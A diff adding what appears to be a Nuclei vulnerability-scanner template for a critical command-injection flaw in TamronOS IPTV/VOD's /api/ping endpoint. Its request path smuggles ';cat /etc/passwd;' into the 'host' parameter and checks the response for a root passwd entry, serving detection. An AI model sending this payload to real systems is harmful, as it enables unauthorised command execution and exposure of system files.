@@ -1,0 +1,30 @@
+id: tamronos-rce
+name: TamronOS IPTV/VOD - Remote Command Execution
+author: pikpikcu
+severity: critical
+description: TamronOS IPTV/VOD contains a remote command execution in the 'host' parameter of the /api/ping endpoint.
+tags:
+- tamronos
+- rce
+- vuln
+- nuclei
+references:
+- https://twitter.com/sec715/status/1405336456923471874
+info:
+  cwe-id: CWE-78
+  cvss-score: 10
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:H
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /api/ping?count=5&host=;cat%20/etc/passwd;&port=80&source=1.1.1.1&type=icmp
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: regex
+    regex:
+    - (?-ms:root:.*:0:0:)
+  - type: status
+    status:
+    - 200
